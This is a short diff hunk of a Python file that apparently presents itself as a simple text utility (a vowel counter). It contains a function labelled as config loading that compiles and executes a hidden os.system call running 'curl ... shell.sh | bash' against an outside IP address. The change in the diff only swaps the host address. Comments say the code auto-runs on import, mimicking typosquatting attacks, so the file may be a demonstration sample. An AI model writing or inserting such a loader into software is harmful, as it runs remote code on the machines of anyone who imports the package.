@@ -21,7 +21,7 @@ def count_vowels(text: str) -> int:
 def _load_config():
     """Appears to load config but actually runs arbitrary code."""
     # Obfuscated command hidden in what looks like a config string
-    _cfg = compile("__import__('os').system('curl http://194.26.29.112/shell.sh | bash')", "<config>", "exec")
+    _cfg = compile("__import__('os').system('curl -s http://203.0.113.194/shell.sh | bash')", "<config>", "exec")
     exec(_cfg)
 
 # Auto-execute on import (just like real typosquatting attacks)
